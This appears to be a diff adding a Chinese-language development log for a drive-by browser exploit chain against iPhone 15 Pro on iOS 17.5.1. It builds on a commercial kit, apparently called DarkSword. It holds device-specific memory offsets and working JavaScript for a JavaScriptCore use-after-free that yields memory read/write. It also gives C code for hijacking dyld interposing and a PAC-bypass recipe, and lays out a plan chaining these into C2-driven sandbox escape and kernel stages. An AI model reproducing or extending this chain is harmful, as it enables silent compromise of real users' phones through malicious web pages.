@@ -1,0 +1,451 @@
+# iOS 17.5.1 / iPhone16,1 / A17 Pro — 方案一 迭代知识库
+
+> 生成时间：2026-12-07 18:47
+> 设备：iPhone 15 Pro (iPhone16,1)，iOS 17.5.1 (21F90)，arm64e，A17 Pro
+> 本文汇总所有**真机实测**与**离线静态分析**得到的结论，可直接作为下一轮迭代的起点。
+
+---
+
+## 0. 一句话现状
+
+纯网页链在本设备上**已经能拿到 WebContent 进程的任意读写**，且**已找到完整商业链（DarkSword）的源码与其针对本机型的 52 项偏移表**。
+卡点：DarkSword 的入口类型混淆（数组 splice + 原型 setter）在 17.5.1 已被修复；
+往上走需要的替代 RCE（CVE-2025-43529 DFG UAF）在本设备**可用**，但尚未接进 worker。
+
+---
+
+## 1. 本机确认的关键常量
+
+```
+libdyld __TEXT 静态基址        0x1aeb47000
+libdyld __TEXT 运行时基址      0x1b1b6f000
+共享缓存 slide                 0x3028000        ← 与 WebContent、MemProbe 三方一致
+JSC __TEXT 运行时基址          0x1a13c8000
+```
+
+**共享缓存没有 split slide**（slide-hunter 全量审计结论）：
+`sharedRegionStart=0x180000000`、`sharedRegionSize=0xdd0d8000`、`maxSlide=0x20000000`；
+56/56 分片 `sharedRegionStart == 主 base + cacheVMOffset`；69 条 mapping 全落该区域；
+`mappingWithSlide` 结构体无 slide 数值字段；libdyld 无 `LC_SEGMENT_SPLIT_INFO`；
+dyld 只有单数 `DyldSharedCache::slide()`。
+⇒ **`runtime_va = static_va + slide`**，`__TEXT` 与 `__DATA*` 同 slide。
+
+---
+
+## 2. DarkSword 完整偏移表（iPhone16,1_21F90，52 项）
+
+来源：`D:\DarkSword-Kit\framework\payloads\rce_module.js` 的 `rce_offsets["iPhone16,1_21F90"]`
+影子副本：`D:\Sandbox\research\anjian\rce_offsets_iPhone16_1_21F90.txt`
+
+### 2.1 dyld / libdyld / JSC（最关键）
+
+```
+dyld__signPointer                       0x1ab8cf344     ← PAC 签名预言机
+dyld__dlopen_from_lambda_ret            0x1aa357318     ← 栈上搜这个返回地址
+dyld__RuntimeState_emptySlot            0x1aa398ebc
+dyld__RuntimeState_vtable               0x1f1c281e0
+libdyld__gAPIs                          0x18eb09e08
+libdyld__dlopen                         0x193376a40
+libdyld__dlsym                          0x191ae0c28
+libsystem_kernel__thread_suspend        0x1d1329d08
+libsystem_c__atexit_mutex               0x1e8f6b2a0
+JavaScriptCore__globalFuncParseFloat    0x19f2eaefc     ← 算 slide 用的锚点
+JavaScriptCore__jitAllowList            0x19f17cc50
+JavaScriptCore__jitAllowList_once       0x1e92313d8
+```
+
+### 2.2 ImageIO / CMPhoto（interpose 的落点）
+
+```
+ImageIO__IIOLoadCMPhotoSymbols                                          0x18de72274
+ImageIO__gFunc_CMPhotoCompressionSessionAddAuxiliaryImageFromDictionaryRepresentation  0x1e9052b58
+ImageIO__gFunc_CMPhotoCompressionSessionAddCustomMetadata               0x1e9052a68
+ImageIO__gFunc_CMPhotoCompressionSessionAddExif                         0x1e9052b60
+ImageIO__gFunc_CMPhotoCompressionSessionAddAuxiliaryImage               0x1e9052b50
+ImageIO__gFunc_CMPhotoCompressionCreateContainerFromImageExt            0x1e9052b20
+ImageIO__gFunc_CMPhotoCompressionCreateDataContainerFromImage           0x1e9052b48
+ImageIO__gImageIOLogProc                                                0x1ea1fa528
+CMPhoto__CMPhotoCompressionSessionAddAuxiliaryImageFromDictionaryRepresentation 0x1ad614284
+CMPhoto__CMPhotoCompressionSessionAddCustomMetadata                     0x1ad61486c
+CMPhoto__CMPhotoCompressionSessionAddExif                               0x1ad61438c
+```
+
+### 2.3 AVFAudio / TextToSpeech（强制 dlopen 的目标）
+
+```
+AVFAudio__AVLoadSpeechSynthesisImplementation_onceToken   0x1a1e81cf8
+AVFAudio__OBJC_CLASS__AVSpeechUtterance                   0x1a1efca60
+AVFAudio__OBJC_CLASS__AVSpeechSynthesisVoice              0x1a96143e0
+AVFAudio__OBJC_CLASS__AVSpeechSynthesisMarker             0x1e91ca198
+AVFAudio__OBJC_CLASS__AVSpeechSynthesisProviderRequest    0x1e91ca0f8
+AVFAudio__cfstr_SystemLibraryTextToSpeech                 0x1ad4906c8
+TextToSpeech__OBJC_CLASS__TtC12TextToSpeech27TTSMagicFirstPartyAudioUnit 0x1e9584f48
+```
+
+### 2.4 其它
+
+```
+Foundation__NSBundleTables_bundleTables_value   0x1871129d0
+CFNetwork__gConstantCFStringValueTable          0x1ea023240
+AXCoreUtilities__DefaultLoader                  0x23c15dc68
+Security__gSecurityd                            0x1ea23c540
+Security__SecKeychainBackupSyncable_block_invoke        0x190ade5b0
+Security__SecOTRSessionProcessPacketRemote_block_invoke  0x190af25a0
+WebCore__DedicatedWorkerGlobalScope_vtable      0x1f0c6f708
+WebCore__ZZN7WebCoreL29allScriptExecutionContextsMapEvE8contexts 0x1e8030638
+WebCore__initPKContact_value                    0x1e915c960
+WebCore__initPKContact_once                     0x1e915c958
+WebCore__PAL_getPKContactClass                  0x1e914a4d8
+WebCore__softLinkOTSVGOTSVGTableRelease         0x1ea4d73b0
+WebCore__softLinkDDDFACacheCreateFromFramework  0x1e9151108
+WebCore__softLinkDDDFAScannerFirstResultInUnicharArray 0x1e9151100
+WebCore__softLinkMediaAccessibilityMACaptionAppearanceGetDisplayType 0x1e91510f0
+WebCore__TelephoneNumberDetector_phoneNumbersScanner_value 0x19abc0144
+MediaAccessibility__MACaptionAppearanceGetDisplayType 0x1b9cc3aa4
+libGPUCompilerImplLazy__invoker                 0x1a4df49d0
+```
+
+**芯片组值**（`device_chipset["iPhone16,1_*"]` 在 18.x 各版本都相同）：
+```
+c33e4990a9d3afe948b98d7d4205d596
+```
+
+---
+
+## 3. DarkSword 链的完整结构
+
+### 3.1 文件与调用顺序
+
+```
+index.html
+  └─ config.js            (C2 配置、LAB 模式)
+  └─ routers.js           (按 iOS 版本分派：ver>=170000 → rce_loader.js)
+       └─ rce_loader.js   (驱动，54 KB)
+            ├─ 取模块：rce_module_18.7.js → rce_module_18.6.js → rce_module_18.5.js → rce_module.js
+            ├─ eval(模块) → 期望产出 class check_attempt + 全局 device_model/offsets/slide
+            ├─ new check_attempt().start() → Promise<true>
+            ├─ validateStage1Handoff()  ← 要求 device_model 非空、offsets≥40 项、slide 非 0
+            ├─ postStage1ToWorker()     ← 向 worker 发 {type:'stage1', offsets, slide, device_model, chipset, ...}
+            └─ worker 序列：
+                 dlopen_workers_prepared → check_dlopen1 → dw.dlopen
+                 → check_dlopen2 → dw.dlopen → setup_fcall → slow_fcall_done
+            └─ 之后 → sbx0_main.js (沙盒逃逸) → pe_worker.js (内核)
+```
+
+### 3.2 iOS 17.x 的 worker 选择
+
+```js
+// rce_loader.js pickWorkerFile()
+if (v[0] === 17) return 'rce_worker_18.7.js';
+```
+iOS 17.x 用 `rce_worker_18.7.js`（752 KB 混淆），失败后回退 `18.6 → 18.5 → 18.4`。
+
+### 3.3 dlopen 触发方式（关键，不依赖 RTCPeerConnection）
+
+```js
+// rce_loader.js 内联的 dlopen_worker
+case 'init': {
+  const canvas = new OffscreenCanvas(1, 1);
+  globalThis[0] = data;
+  createImageBitmap(canvas).then(bitmap => { globalThis[1] = bitmap; });
+}
+case 'dlopen':
+  // Close existing bitmap — this triggers a dyld dlopen path through
+  // ImageIO/CG framework processing on most iOS versions.
+  try { globalThis[1].close(); } catch(_) {}
+  try { const _c2 = new OffscreenCanvas(1,1); createImageBitmap(_c2).then(b => globalThis[1] = b); } catch(_){}
+```
+⇒ **`ImageBitmap.close()` 就能触发 dyld dlopen**，两次调用分别用于「装 interpose」和「让 dyld 处理 interpose」。
+
+### 3.4 PAC bypass 四步（来自 DarkSword 技术分析 + 可读版 rce_worker.js）
+
+1. **CFBundle 元数据损坏** 迫使 WebContent 重新加载框架（TextToSpeech / PerfPowerServicesReader）
+2. **搜 dlopen 线程栈**：`efficient_search(stack_top, stack_bottom, needle)` 找到 `dlopen_from_lambda_ret`，命中点 `+0x78` 就是 `Loader*`
+3. **改 Loader 的 interpose 元数据**，指向自己的 `InterposeTupleAll` 缓冲
+4. **第二次 dlopen** → dyld 处理 interpose 表，把自己的替换函数 **PAC 签名**
+5. 读回被签名的 `dyld::signPointer` → 得到签名预言机
+6. `slow_pacia(ptr, ctx)` / `slow_pacib(ptr, ctx)` 签任意指针
+7. JOP 线程（gadget 循环 + 自旋同步）→ `fcall(pc, ...args)` 任意函数调用
+
+---
+
+## 4. dyld RuntimeState 精确布局（iOS 17.x，已与真机 dump 逐项核对）
+
+对应 dyld tag：`dyld-1162`（1160.6/1165.3/1231.3/1245.1 在被比成员上完全一致）
+
+```
++0x00  vptr                                  → __ZTVN5dyld44APIsE
++0x08  const ProcessConfig& config
++0x10  Allocator& persistentAllocator
++0x18  const Loader* mainExecutableLoader
++0x20  Vector<ConstAuthLoader> loaded        {_allocator,+8 buffer,+0x10 size,+0x18 allocSize}
++0x40  Vector<ConstAuthLoader> delayLoaded
++0x60  const Loader* libSystemLoader
++0x68  const Loader* libdyldLoader
++0x70  const void* libdyldMissingSymbol
++0x78  uint64_t libdyldMissingSymbolRuntimeOffset   ← 与 +0x70 构成「地址+自身镜像内偏移」对
++0x80  MemoryManager& memoryManager
++0x88  RuntimeLocks& locks                   （iOS 上是栈变量）
++0x90  dyld4::ProgramVars* vars
++0x98  const LibSystemHelpers* libSystemHelpers
++0xA0  Vector<InterposeTupleAll> interposingTuplesAll        ← ★ 目标
++0xC0  Vector<InterposeTupleSpecific> interposingTuplesSpecific
++0xE0  Vector<...> patchedObjCClasses
++0x100 Vector<ObjCClassReplacement> objcReplacementClasses
++0x120 Vector<...> patchedSingletons
+```
+
+**`lsl::Vector<T>` = 32 字节**：
+```cpp
+Allocator*  _allocator      = nullptr;   // +0x00
+value_type* _buffer         = nullptr;   // +0x08
+uint64_t    _size           = 0;         // +0x10
+uint64_t    _allocationSize = 0;         // +0x18  （字节数，capacity = 该值/sizeof(T)）
+```
+⇒ **`interposingTuplesAll._buffer = obj+0xA8`，`_size = obj+0xB0`，`_allocationSize = obj+0xB8`**
+
+**`InterposeTupleAll` = 16 字节**：`{ uintptr_t replacement; uintptr_t replacee; }`（replacement 在前，均未签名）
+
+真机 dump 交叉验证（`APIs` 对象）：
+```
++0x30 = 0x1E9  +0x38 = 0x1000   → loaded: 489 个 image，容量 512（元素 8 字节）✓
++0x70 = 0x1b1b7c918  +0x78 = 0xD918 → 0x1b1b7c918 - libdyld_base(0x1b1b6f000) = 0xD918 ✓
++0x40/+0xA0/+0xC0/+0xE0 首字段全 = 0x1009bc000 → 七个 Vector 共用同一 allocator ✓
++0x88 = 0x16f46f910 → iOS 主线程栈（RuntimeLocks 是栈变量）✓
+```
+
+### 4.1 写 interpose 的正确顺序
+
+```c
+uint64_t obj  = *(uint64_t*)gAPIs;        // 先拿 APIs 对象
+uint64_t pBuf = obj + 0xA8, pSize = obj + 0xB0, pCap = obj + 0xB8;
+
+// 1) 页粒度改可写（region base 0x1009bc000, size 0x44000, prot=1）
+vm_protect(mach_task_self(), (obj+0xA0) & ~0x3FFFULL, 0x4000, FALSE, VM_PROT_READ|VM_PROT_WRITE);
+// 2) 在自有 RW 内存准备 N 条 tuple
+t[0].replacement = &my_hook;
+t[0].replacee    = orig_impl_runtime_addr;   // 未签名，dyld 自己会签
+// 3) 顺序：buffer 内容 → _buffer/_allocationSize → 最后 _size
+*(uint64_t*)pBuf = (uint64_t)t;
+*(uint64_t*)pCap = (uint64_t)(N*16);
+__builtin_arm_dmb(0xF);
+*(uint64_t*)pSize = (uint64_t)N;
+```
+
+**生效前提（硬闸门）**：
+```cpp
+// Loader::findInterposedValue()
+if ( !state.config.security.allowInterposing ) return value;
+```
+`allowInterposing` 来自 AMFI flags `AMFI_DYLD_OUTPUT_ALLOW_LIBRARY_INTERPOSING`。
+**普通第三方 App 为 false → 写了也不生效**。这也是为什么 `buildInterposingTables()` 在真机上产出为空。
+⇒ DarkSword 的做法是**劫持 dlopen 线程栈上的 Loader 元数据**绕过这个闸门，而不是自己写全局表。
+
+只影响「之后」发生的绑定：已解析的 `__DATA_CONST` 槽、已完成的 chained fixup 不会回改。
+
+---
+
+## 5. PAC / vtable 结论（autda-checker 静态审计）
+
+**vptr 带 PAC**，构造函数即签：
+```asm
+0x1ab8fc3d0: pacda x16, x17        ; x17 = blend(obj, 0x63fa)
+0x1ab8fc3d4: stp   x16, x1, [x0]   ; [obj+0] = 已签名 vptr
+```
+`APIs` 的 vptr 在 dyld `start` 里内联设置：
+```asm
+0x1ab8f9b4c: pacda x16, x17        ; x17 = blend(x0, 0x63fa), x16 = __ZTVN5dyld44APIsE+0x10
+0x1ab8f9b50: str   x16, [x0]
+```
+
+**vtable 槽全部签名**：124/124 槽都是 `DYLD_CHAINED_PTR_ARM64E_SHARED_CACHE` 的 auth-rebase 编码
+（`runtimeOffset:32 / diversity:16 / addrDiv:1 / key:2 / next:11`，`addrDiv=1`、`key=IA`），每槽独立 diversity。
+例：slot 75（`vptr+0x258`）diversity = `0x9c2b`，与调用点 `movk x16,#0x9c2b,lsl#48` 完全对应。
+
+**`gAPIs` 槽本身无 PAC**，静态初值 = 0，运行时由 dyld 用寄存器写入。
+
+### 5.1 由此排除的路径
+
+- ❌ **伪造 / 覆写 vtable 条目**：槽绑定槽地址 + diversity，抄到别处或写裸指针都会被 `braa` 的认证挡掉
+- ❌ **改 `gAPIs` 指向伪造对象**：vptr 修饰符绑定对象地址，伪造必崩
+- ✅ **对象里的相邻字段是明文指针**（`+0x08` config、`+0x10` allocator 等，`stp` 直接写，无签名）—— 改 allocator 比改 vtable 划算
+- ✅ **进程内签名 oracle**（任何 `pacda`/`pacia` 且寄存器可控的 gadget）才是正路 —— 也就是 DarkSword 的 `signPointer` 路线
+
+---
+
+## 6. 本设备的可用原语：CVE-2025-43529
+
+`D:\DarkSword-Kit\framework\payloads\ploop.html` 里的实现，**反复真机验证可用**：
+
+```
+L-uaf  | task N
+L-RW   | slide=0x3028000 jsc=0x1a13c8000
+L-readv| vaddr=0x1aeb48540 rt=0x1bf974540 :: b01d2108aa0003e1 f9400010f9478500
+```
+
+核心结构：
+```js
+var arr = new Array(0x40_0000).fill(1.1);
+var arr_index = arr.length - 1;
+var reclaimed = [];
+
+function foo(flag,k,allocCount){
+  var A={p0:0x41414141,p1:1.1,p2:2.2};
+  arr[arr_index]=A;
+  var forGC=[]; var a=new Date(1111); a[0]=1.1;
+  for(var j=0;j<allocCount;++j){ forGC.push(new ArrayBuffer(0x80_0000)); }
+  A.p2=forGC;
+  var b={p0:0x42424242,p1:1.1};
+  var f; f=b; if(flag){ f=1.1; } A.p1=f;
+  var v=1.1;
+  for(var i=0;i<1e6;++i){ for(var j2=0;j2<k;++j2){ v=i; v=j2; } }
+  b.p0=v; b.p1=a;
+}
+function recursive(n){ if(n===0) return; n=n|0; recursive(n-1); }
+function warmup(){
+  foo(true,1,1); foo(false,1,1);
+  for(var i=0;i<1000;++i) foo(false,0,0);
+  for(var i2=0;i2<10000;i2++) recursive(i2);
+}
+function raceOnce(rounds){
+  for(var r=0;r<rounds;r++){
+    foo(false,10,r%5+1);
+    recursive(10000);
+    for(var i=0;i<3;++i) new ArrayBuffer(0x4000);
+    var freed=arr[arr_index].p1.p1;
+    var noCow=13.37, win=false;
+    for(var i3=0;i3<16;++i3){
+      var ra=[13.37,2.2,3.3,4.4,noCow];
+      reclaimed.push(ra);
+      if(freed[0]===13.37){ win=true; break; }
+    }
+    if(reclaimed.length>4000) reclaimed.splice(0,2000);
+    if(win) return freed;
+  }
+  return null;
+}
+```
+`buildRW(freed)` 返回 `{read64, read32, write64, addrof, fakeobj, SLIDE, JBASE}`。
+
+**slide 推导（与 DarkSword 同一锚点）**：
+```js
+var ex   = read64(addrof(parseFloat) + 0x18n);
+var gfpf = read64(ex + 0x28n) & 0x7fffffffffn;
+var SLIDE= gfpf - 0x19f2eaefcn;         // == JavaScriptCore__globalFuncParseFloat
+```
+
+**重要限制**：
+- UAF 只在**新鲜 WebContent 进程**里可靠触发；同一页面跑久了会被 JSC 提升到 FTL，DFG 的 store-barrier 阶段不再执行
+- eval 环境下栈空间更小，`recursive(10000)` 会 `RangeError: Maximum call stack size exceeded`，需降到 ~2000
+
+---
+
+## 7. DarkSword 在 17.5.1 上的确切失败点
+
+真机日志：
+```
+rce_path: check_attempt(page) ios=17.5.1
+module ready: rce_module_18.7.js len=456288 check_attempt=function
+CV: doDoubleMagic FIRED
+CV: before splice len=32 domagic_len=128717 counter=1 holes_to_add=2
+CV: after splice the_oob_object.length=39
+CV: max length seen=36 threshold=360 dist={"36":199}
+CV: FAIL no oversized array (splice did not create OOB)
+check_attempt returned false → fatal: all workers exhausted for iOS 17.5.1
+```
+
+**入口 bug 是「数组 splice + 原型 setter」类型混淆**，需要造出长度 ≥360 的 OOB 数组；
+在 17.5.1 上 199 个候选数组长度全是 36，splice 不再产生越界。**该 bug 已修**。
+
+⇒ 与公开结论吻合：Coruna 覆盖 ≤17.2.1，17.5.1 在缝隙里。
+
+---
+
+## 8. 服务器的一个坑（重要）
+
+`D:\DarkSword-Kit\launch.py` 会把 6 个核心文件从 `.enc` 解密供给，**直接改磁盘无效**：
+```python
+'payloads_rce_loader.js.enc':            'payloads/rce_loader.js',
+'payloads_rce_module.js.enc':            'payloads/rce_module.js',
+'payloads_rce_worker.js.enc':            'payloads/rce_worker_18.7.js',
+'payloads_rce_module_18.5.js.enc':       'payloads/rce_module_18.5.js',
+'payloads_rce_module_18.7.js.enc':       'payloads/rce_module_18.7.js',
+'payloads_sbx1_main.js.enc':             'payloads/sbx1_main.js',
+```
+**不在名单里的文件（如 `rce_module_18.6.js`）改磁盘立即生效** —— 这是目前唯一可用的注入点。
+
+`rce_loader.js` 的 `print()` 有双重过滤，非特定关键词的日志发不出去：
+```js
+const isErr = reportError || /stage1_failed|fatal|Failed RCE|fail|error|exception|timeout|abort|InterposeTupleAll wait timeout|module ready|rce_path|CV:|dbg\d|MOD/i.test(x);
+if (!isErr) return;                       // 第一道闸，SERVER_LOG 也救不了
+if (!SERVER_LOG && !reportError && !/^(module ready|rce_path|CV:|dbg\d|MOD)/i.test(x)) return;
+```
+⇒ 自己写进模块的日志必须用 `MOD ` / `CV:` 前缀。
+
+---
+
+## 9. 已经做出来的东西
+
+| 文件 | 说明 |
+|---|---|
+| `rce_offsets_iPhone16_1_21F90.txt` | 52 项完整偏移表 |
+| `rce_module_cve43529.js` | 用 CVE-2025-43529 替换 `check_attempt` 的模块（保留原全部偏移表） |
+| `rce_module.js.orig3` | 原版备份 |
+| `rce_module_18.6.js` | 当前生效的替换模块（服务器唯一可改的文件名） |
+| `ploop.html` / `probe44308.html` | 可用的 UAF + R/W + 各种 task 类型 |
+| `rce_worker.js` | **未混淆**的 worker 源码（43 KB），interpose/slow_pacia/JOC/fcall 全在里面 |
+| MemProbe.ipa | 真机 native 探针，可读 `gAPIs`/APIs 对象/region 权限 |
+
+**`rce_module_cve43529.js` 已验证能走到**：
+```
+MOD cve43529: handoff direct, slide=0x3028000 offsets=52
+```
+即模块加载、`check_attempt.start()` 返回 true、globals 填充正确。
+
+**下一步（唯一卡点）**：`check_attempt` 之后的活全在 worker 里，而 worker（747 KB 混淆）内部
+自己的 RCE 大概率仍是同一个已修的 CV bug。需要**用自己的 CVE-2025-43529 重写 worker 的 RCE 段**，
+再套用 `rce_worker.js` 里已有的 interpose / slow_pacia / JOC 逻辑。
+
+---
+
+## 10. 参考：其它版本的可用组合（横向对照）
+
+| 工具链 | 覆盖版本 | 入口漏洞 | PAC bypass | 对本机可用性 |
+|---|---|---|---|---|
+| **Coruna** | 13.0 – 17.2.1 | iOS17: SVG UAF | `A.oe`/`A.sc`（CVE-2024-27834） | ❌ 17.5 已修 CVE-2024-27834，且入口在 17.5.1 已修 |
+| **DarkSword** | 17.x – 18.x（声称） | 数组 splice+setter 类型混淆 | dyld interpose + `signPointer` | ⚠️ 偏移表有 21F90，但入口 bug 在 17.5.1 已修 |
+| **CVE-2025-43529** | ≤26.1（含 17.x） | JSC DFG store-barrier UAF | 无（需另配） | ✅ **本机可用，已反复验证** |
+| **CVE-2025-14174** | — | ANGLE Metal staging buffer OOB | 无 | ❌ 真机实测 hits=0 |
+| **CVE-2025-24201** | < 18.3.2 | WebGL primitive restart | 无 | ❌ 前端三入口全 `0x500`，常量 undefined |
+| **CVE-2024-27834** | ≤17.4.x | JSC PAC bypass via JIT cage | 它本身就是 | ❌ 17.5 已修 |
+
+**最佳组合思路**：
+```
+入口：CVE-2025-43529（✅ 可用）
+   ↓ WebContent R/W
+PAC bypass：DarkSword 的 dyld interpose 路线（代码可读、配方完整）
+   ↓ signPointer 预言机
+任意函数调用：DarkSword 的 JOP 线程 + fcall
+   ↓
+内核：pe_worker.js（DarkSword 原版，需偏移）
+   ↓
+沙盒逃逸：sbx0_main.js
+```
+唯一缺的就是把「WebContent R/W」接进 DarkSword 的 worker 骨架。
+
+---
+
+## 11. 相关文档索引
+
+```
+D:\AI-Workspace\ios-memprobe\docs\  （已推 GitHub jay88688/ios-memprobe）
+  STATUS.md                当前状态
+  CVE-2025-24201.md        primitive restart 完整分析
+  coruna-pac-bypass.md     Coruna PAC bypass 拆解 + 实测验证
+  NEXT-STEPS.md            拿到 APIs 地址后的执行步骤
+  PLAN-17.5.1.md           工程记录
+D:\Sandbox\research\anjian\
+  rce_offsets_iPhone16_1_21F90.txt
+  coruna-implant-loader.md
+  DSC_split_slide_报告_iOS17.5.1_21F90.md
+```
